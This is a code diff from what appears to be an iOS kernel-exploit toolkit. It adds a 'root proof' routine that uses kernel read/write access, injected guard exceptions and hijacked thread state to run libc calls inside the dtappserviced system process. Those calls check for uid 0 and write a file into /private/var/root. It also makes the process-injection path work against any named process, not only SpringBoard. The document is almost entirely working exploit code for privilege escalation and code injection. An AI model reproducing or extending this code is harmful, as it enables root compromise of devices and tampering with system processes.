@@ -15,6 +15,7 @@
 #import <pthread.h>
 #import <stdarg.h>
 #import <stdatomic.h>
+#import <stdio.h>
 #import <unistd.h>
 
 static NSString* const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
@@ -729,7 +730,71 @@ static BOOL RCDuoRunOverlay(RCDuoAddressSpace* space, uint64_t targetThread, uin
     RCLog(logger, @"RC DUO CALL overlay=PASS window=0x%016llx icon=bouncing-terminus", window);
     return YES;
 }
-static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
+static BOOL RCDuoRunRootProof(RCDuoAddressSpace* space, uint64_t targetThread, uint64_t targetOriginalOptions, mach_port_t exceptionPort, RCDuoExceptionMessage* pending, BOOL* pendingActive,
+                              uint32_t targetPID, krw_log_block_t logger, NSError** error) {
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t geteuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "geteuid");
+    uint64_t openFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+    uint64_t writeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "write");
+    uint64_t closeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "setjmp");
+    if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
+    if (!getuidFn || !geteuidFn || !openFn || !writeFn || !closeFn || !mallocFn || !setjmpFn)
+        return RCFail(error, 164, @"root proof libc symbols were unavailable");
+
+    enum { RCProofStringCapacity = 0x200, RCProofRegisterCount = 10, RCProofChunkSize = RCProofRegisterCount * sizeof(uint64_t) };
+    char strings[RCProofStringCapacity] = {0};
+    size_t length = 0, pathOffset = 0, messageOffset = 0;
+    const char* path = "/private/var/root/rc_uid0_proof.txt";
+    char message[128] = {0};
+    snprintf(message, sizeof(message), "UID0_OK target_pid=%u caller_pid=%u\n", targetPID, (unsigned)getpid());
+    if (!RCAppendCString(strings, sizeof(strings), &length, path, &pathOffset) || !RCAppendCString(strings, sizeof(strings), &length, message, &messageOffset))
+        return RCFail(error, 166, @"root proof string table is too large");
+    size_t messageLength = strlen(message);
+
+    uint64_t arguments[8] = {RCProofStringCapacity};
+    uint64_t buffer = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, arguments, 1, NULL, 0, &buffer, error, @"root-malloc") || !buffer)
+        return NO;
+    for (size_t offset = 0; offset < length; offset += RCProofChunkSize) {
+        uint64_t savedRegisters[RCProofRegisterCount] = {0};
+        size_t amount = MIN(sizeof(savedRegisters), length - offset);
+        memcpy(savedRegisters, strings + offset, amount);
+        arguments[0] = buffer + offset;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, arguments, 1, savedRegisters, RCProofRegisterCount, NULL, error, @"root-copy"))
+            return NO;
+    }
+
+    uint64_t uid = 0, euid = 0, fd = 0, written = 0, closed = 0;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, getuidFn, NULL, 0, NULL, 0, &uid, error, @"root-getuid") ||
+        !RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, geteuidFn, NULL, 0, NULL, 0, &euid, error, @"root-geteuid"))
+        return NO;
+    arguments[0] = buffer + pathOffset;
+    arguments[1] = 0x601ULL; // O_WRONLY | O_CREAT | O_TRUNC
+    arguments[2] = 0600;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, openFn, arguments, 3, NULL, 0, &fd, error, @"root-open"))
+        return NO;
+    if ((int64_t)fd < 0) {
+        RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%lld open_failed=1", targetPID, uid, euid, (long long)fd);
+        return RCFail(error, 180, @"remote root open failed");
+    }
+    arguments[0] = fd;
+    arguments[1] = buffer + messageOffset;
+    arguments[2] = messageLength;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, writeFn, arguments, 3, NULL, 0, &written, error, @"root-write"))
+        return NO;
+    arguments[0] = fd;
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, closeFn, arguments, 1, NULL, 0, &closed, error, @"root-close"))
+        return NO;
+    RCLog(logger, @"RC ROOT RESULT pid=%u getuid=%llu geteuid=%llu open_fd=%llu write=%llu/%llu close=%llu", targetPID, uid, euid, fd, written, (unsigned long long)messageLength, closed);
+    if (uid != 0 || euid != 0) return RCFail(error, 181, @"target did not report uid=0");
+    if (written != messageLength || closed != 0) return RCFail(error, 182, @"remote root write or close mismatch");
+    return YES;
+}
+
+static BOOL RCRunDuoRemoteCall(const char* targetName, BOOL rootProof, krw_log_block_t logger, NSError** error) {
+    if (!targetName || !*targetName) return RCFail(error, 1, @"RemoteCall target name is missing");
     if (gRCDuoWorkerIOQuarantined) return RCFail(error, 2, @"a previous RemoteCall retained unsafe kernel state; reboot required");
     if (!RCDemoCurrentLayout()) return RCFail(error, 1, @"RemoteCall requires a resolved layout");
     if (!krw_info().kernelBase) return RCFail(error, 2, @"KRW is not initialized");
@@ -758,13 +823,21 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     RCDuoExceptionMessage pending = {0};
     RCDuoThreadState originalState = {0};
     BOOL success = NO;
-    RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
-    pid_t springBoardPID = -1;
+    RCLog(logger, @"RC DUO BEGIN target=%s root=%d slide=0x%016llx", targetName, rootProof, info.kernelSlide);
+    pid_t targetPID = -1;
     selfTask = o->self_task;
-    if (!RCResolveProcByName("SpringBoard", &targetProc, &springBoardPID, &operationError)) {
+    if (!RCResolveProcByName(targetName, &targetProc, &targetPID, &operationError)) {
         goto cleanup;
     }
-    if (!RCDemoResolveTaskForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid)) {
+    BOOL threadResolved = NO;
+    if (rootProof) {
+        uint32_t targetThreadCount = 0;
+        threadResolved = RCDemoResolveWorkerThreadForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid, &targetThreadCount);
+        if (threadResolved) RCLog(logger, @"RC DUO THREADS target=%s pid=%d count=%u chosen_ctid=0x%x", targetName, targetPID, targetThreadCount, targetCtid);
+    } else {
+        threadResolved = RCDemoResolveTaskForProc(targetProc, &targetTask, &targetThread, &targetTro, &targetCtid);
+    }
+    if (!threadResolved) {
         operationError = RCError(24, @"process task lookup failed");
         goto cleanup;
     }
@@ -773,8 +846,8 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
                                  !RCRead32(targetTask + o->task_shared_region_slide, &targetSharedCacheSlide, &operationError, @"remote-call target shared-cache slide"))) {
         goto cleanup;
     }
-    if (RCDemoPIDForName("SpringBoard") != springBoardPID) {
-        operationError = RCError(40, @"PID hash target no longer matches live SpringBoard");
+    if (RCDemoPIDForName(targetName) != targetPID) {
+        operationError = RCError(40, [NSString stringWithFormat:@"PID hash target no longer matches live %s", targetName]);
         goto cleanup;
     }
     if (!RCRead64(targetTro + RCThreadROActionsOffset, &originalActionsPointer, &operationError, @"thread_ro exception actions") ||
@@ -820,7 +893,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         operationError = RCError(67, @"guard exception fields were not monotonic on H18");
         goto cleanup;
     }
-    RCLog(logger, @"RC DUO TARGET pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x list=head-oldest", springBoardPID, targetProc, targetTask, targetThread, targetTro,
+    RCLog(logger, @"RC DUO TARGET name=%s pid=%d proc=0x%016llx task=0x%016llx thread=0x%016llx tro=0x%016llx ctid=0x%x", targetName, targetPID, targetProc, targetTask, targetThread, targetTro,
           targetCtid);
     exceptionPort = RCCreateExceptionPort(&operationError);
     if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
@@ -881,7 +954,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     actionsMayBeInstalled = YES;
     // The worker arms AST_GUARD only after the action is live.
     injectionPatched = YES;
-    if (!RCWaitException(exceptionPort, &pending, 10000, &operationError, @"SpringBoard EXC_GUARD")) goto cleanup;
+    if (!RCWaitException(exceptionPort, &pending, 12000, &operationError, [NSString stringWithFormat:@"%s EXC_GUARD", targetName])) goto cleanup;
     pendingActive = YES;
     if (!RCExceptionIsInjectedGuard(&pending, guardCode)) {
         operationError = RCError(65, [NSString stringWithFormat:@"first trap was not the injected EXC_GUARD: exception=%u code=0x%016llx", pending.exception, pending.codeCount ? pending.code[0] : 0]);
@@ -901,10 +974,15 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     BOOL getpidPassed = RCDuoRemoteDispatch(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint64_t)(uintptr_t)getpidSymbol, NULL, 0, NULL, 0,
                                             &remotePID, &operationError, @"getpid");
     pid_t observedPID = (pid_t)remotePID;
-    BOOL overlayPassed =
-        getpidPassed && observedPID == springBoardPID && RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
-    if (getpidPassed && observedPID != springBoardPID && !operationError) {
-        operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, springBoardPID]);
+    BOOL rootPassed = NO, overlayPassed = NO;
+    if (getpidPassed && observedPID == targetPID) {
+        if (rootProof) {
+            rootPassed = RCDuoRunRootProof(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, (uint32_t)targetPID, logger, &operationError);
+        } else {
+            overlayPassed = RCDuoRunOverlay(&addressSpace, targetThread, targetOriginalOptions, exceptionPort, &pending, &pendingActive, logger, &operationError);
+        }
+    } else if (getpidPassed && !operationError) {
+        operationError = RCError(46, [NSString stringWithFormat:@"remote getpid returned %d, expected %d", observedPID, targetPID]);
     }
     if (!pendingActive) goto cleanup;
     BOOL validReturnTrap = pending.exception == EXC_BAD_ACCESS && pending.codeCount >= 2 && pending.code[1] == UINT64_C(0x401);
@@ -916,12 +994,12 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     if (!RCWrite64(guardWordAddress, originalGuardWord, &operationError, @"task_exc_guard restore")) goto cleanup;
     guardPatched = NO;
     if (!RCPrepareCrossProcessExceptionReply(targetThread, targetOriginalOptions, @"restore", &operationError)) goto cleanup;
-    if (!RCReplyException(&pending, &restoreState, &operationError, @"SpringBoard original state")) goto cleanup;
+    if (!RCReplyException(&pending, &restoreState, &operationError, @"target original state")) goto cleanup;
     pendingActive = NO;
     /* A rejected state reply re-delivers the 0x401 fault immediately. Keep
      * servicing the port long enough to prove that SpringBoard actually left
      * exception delivery instead of declaring success and causing a respring. */
-    if (RCWaitException(exceptionPort, &pending, 750, NULL, @"SpringBoard restore verification")) {
+    if (RCWaitException(exceptionPort, &pending, 750, NULL, @"target restore verification")) {
         pendingActive = YES;
         operationError = RCError(169, @"final thread-state restore was rejected");
         goto cleanup;
@@ -929,9 +1007,9 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
     // Keep helper objects alive until every delayed model unload completes.
     if (!RCQuiesceTransport(180000, &operationError, @"post-target-resume")) goto cleanup;
     postTargetQuiesced = YES;
-    RCLog(logger, @"RC DUO RESULT function=getpid value=%d expected=%d", observedPID, springBoardPID);
-    if (!overlayPassed) {
-        if (!operationError) operationError = RCError(167, @"RemoteCall overlay failed");
+    RCLog(logger, @"RC DUO RESULT target=%s function=getpid value=%d expected=%d", targetName, observedPID, targetPID);
+    if (rootProof ? !rootPassed : !overlayPassed) {
+        if (!operationError) operationError = RCError(167, rootProof ? @"RemoteCall root proof failed" : @"RemoteCall overlay failed");
         goto cleanup;
     }
     // Resolve the replacement thread_ro, then let XNU clear its signed action.
@@ -990,7 +1068,7 @@ static BOOL RCRunDuoRemoteCall(krw_log_block_t logger, NSError** error) {
         targetNoPtrauthEnabled = NO;
         actionsMayBeInstalled = NO;
     }
-    RCLog(logger, @"RC DUO PASS function=remote-call pid=%d thread=0x%016llx restore=state,fields,task-guard,machine-flags handler=cleared", observedPID, targetThread);
+    RCLog(logger, @"RC DUO PASS target=%s function=remote-call pid=%d thread=0x%016llx restore=state,fields,task-guard,machine-flags handler=cleared", targetName, observedPID, targetThread);
     success = YES;
 cleanup:
     if (gRCDuoWorkerIO.postWakeScript && !postWakeRestored) {
@@ -1066,9 +1144,9 @@ cleanup:
     return success;
 }
 
-BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+static BOOL krw_duo_run(const char* targetName, BOOL rootProof, krw_log_block_t logger, NSError** error) {
     if (gRCDuoWorkerIO.state || !RCDuoWorkerIOConnect(&gRCDuoWorkerIO, error)) return NO;
-    BOOL passed = RCRunDuoRemoteCall(logger, error);
+    BOOL passed = RCRunDuoRemoteCall(targetName, rootProof, logger, error);
     if (!gRCDuoWorkerIOQuarantined) {
         if (krw_transport_quiesce(180000) == KRWStatusOK) RCDuoWorkerIOClose(&gRCDuoWorkerIO);
         if (gRCDuoWorkerIO.state) {
@@ -1078,4 +1156,12 @@ BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
         }
     }
     return passed;
+}
+
+BOOL krw_duo_remote_call(krw_log_block_t logger, NSError** error) {
+    return krw_duo_run("SpringBoard", NO, logger, error);
+}
+
+BOOL krw_duo_root_call(krw_log_block_t logger, NSError** error) {
+    return krw_duo_run("dtappserviced", YES, logger, error);
 }
